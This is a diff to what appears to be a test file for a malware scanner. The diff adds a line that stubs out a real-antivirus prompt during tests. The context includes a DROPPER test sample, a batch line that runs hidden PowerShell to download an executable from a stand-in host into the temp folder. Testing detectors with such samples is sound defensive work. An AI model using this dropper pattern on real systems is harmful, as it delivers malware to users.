@@ -4,6 +4,7 @@ sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
 _tmp = tempfile.TemporaryDirectory()
 os.environ["SECONDOPINION_HOME"] = os.path.join(_tmp.name, "home")
 from secondopinion import store, swarm, watcher
+from secondopinion import firstwall; firstwall.ask = lambda *a: None      # samples must not alarm the real antivirus
 from secondopinion.scanner import analyze
 
 DROPPER = (b'@echo off\npowershell -w hidden -c "iwr http://example.invalid/a.exe -OutFile %TEMP%\\a.exe"\n'
